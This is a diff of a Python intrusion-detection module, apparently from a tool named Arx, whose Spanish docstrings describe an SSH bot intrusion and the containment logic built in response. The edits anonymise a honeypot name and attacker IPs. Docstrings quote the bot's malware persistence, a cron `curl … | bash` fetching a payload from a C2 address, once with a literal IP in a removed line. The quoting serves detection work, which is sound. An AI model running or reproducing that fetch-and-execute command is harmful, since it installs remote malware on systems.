@@ -1,9 +1,9 @@
 """Arx · intrusion: cuando las señales deterministas dicen «intrusión», Arx actúa en el acto (0.1.0).
 
-Origen: señuelo HTV-FS01, 8 de diciembre. Un bot entró por SSH con una contraseña débil en la cuenta `test`, dejó su
+Origen: en pruebas, 8 de diciembre. Un bot entró por SSH con una contraseña débil en la cuenta `test`, dejó su
 programa en /var/tmp/.update-logs y persistencia en cron (`curl … | bash`). Arx vio cada paso a tiempo (el acceso nuevo,
 el binario sospechoso a los 38 s, el crontab) pero cada uno por separado, y lo serio («bloquear la cuenta», «quitar la
-persistencia») esperaba la palabra de una persona que no estaba: el bot corrió 19 h.
+persistencia») esperaba la palabra de una persona que no estaba, y el bot siguió corriendo.
 
 Aquí los hallazgos se agrupan por ACTOR (la cuenta a la que se atribuyen: la que entró, la dueña del proceso, la que
 escribió el crontab o puso el bit) en una ventana de 24 h, y cada uno aporta una CLASE de señal: acceso, ejecución,
@@ -892,8 +892,8 @@ ARTIFACT_MAX = 64 * 1024
 
 
 def _artifact_c2(user: str) -> list[tuple[str, int]]:
-    """Las direcciones IP literales que nombran los scripts y el crontab que dejó la cuenta (señuelo: `.c` hace
-    `curl -s 195.24.237.240/.x/black3 | bash`): un malware nombra a su C2. Solo IP literales, nunca nombres (un
+    """Las direcciones IP literales que nombran los scripts y el crontab que dejó la cuenta (servidor de pruebas:
+    `.c` hace `curl -s <IP>/.x/black3 | bash`): un malware nombra a su C2. Solo IP literales, nunca nombres (un
     script puede citar github.com, que es de todos). Revisión 0.1.2, 03-H5: lo que alguien ESCRIBE en un fichero no
     elige qué se corta (un `/tmp/u.sh` con las IP de Telegram, de la IA y del espejo dejaba al servidor sin alertas ni
     actualizaciones): esto va al informe; se corta solo lo que el kernel vio salir de la cuenta."""
@@ -1191,7 +1191,7 @@ def _drop_jobs(user: str) -> list[str]:
 
 
 def _can_log_in(user: str) -> bool:
-    """¿Es una puerta? Con shell de entrada y con contraseña o llaves, también una cuenta de sistema (señuelo HTV-FS01:
+    """¿Es una puerta? Con shell de entrada y con contraseña o llaves, también una cuenta de sistema (en pruebas:
     `backup`, uid 34, con /bin/bash y la contraseña que el bot adivinó desde dentro, quedó abierta tras la contención)."""
     from arx.modules import response
     try:
@@ -1293,8 +1293,8 @@ def _net24(ip: str) -> str | None:
 def siblings(user: str, actor: dict, d: dict) -> list[str]:
     """Las otras cuentas que entraron con contraseña desde el origen de una intrusión ya confirmada (la misma IP
     pública; o su red /24 si además la contraseña se adivinó tras una ráfaga), en la ventana y sin contener aún. Una
-    /24 sola no basta: la comparten un operador móvil, una nube o una oficina. Señuelo HTV-FS01: el bot entró como `test` desde
-    77.239.124.217 y el mismo operador, horas después, como `backup` desde 77.239.124.220: contener solo `test` dejó
+    /24 sola no basta: la comparten un operador móvil, una nube o una oficina. En pruebas, el bot entró como `test`
+    desde una IP y el mismo operador, horas después, como `backup` desde otra de su /24: contener solo `test` dejó
     `backup` abierta con una contraseña que el atacante conoce. Root no: de root nunca hay contención automática."""
     # solo direcciones públicas: la del propio servidor o una de la red local la comparten todas sus cuentas (quien
     # ataca desde dentro se atribuye por su proceso, no por su IP)
@@ -1494,7 +1494,7 @@ def history_intrusions(events=None, days: int = RETRO_DAYS, d: dict | None = Non
 def retro_hunt(cfg: dict | None = None, enforce: bool = True, days: int = RETRO_DAYS, events=None,
                force: bool = False) -> list[dict]:
     """Lo que entró ANTES de que Arx lo juzgara (al instalar, o al actualizar desde una versión que no tenía esta regla)
-    pasa por la misma regla que en vivo. Señuelo HTV-FS01, 10-dic: rc6 erradicó `test` pero no miró `backup`, cuya
+    pasa por la misma regla que en vivo. Servidor de pruebas, 10-dic: rc6 erradicó `test` pero no miró `backup`, cuya
     contraseña el bot adivinó dos días antes desde dentro; seguía abierta. Las cuentas con una intrusión confirmada en su
     historia, y sus hermanas (mismo origen), se contienen ahora: la cuenta, sus restos, su C2 y su origen.
     Una vez por versión (salvo `force`). Devuelve los informes de contención."""
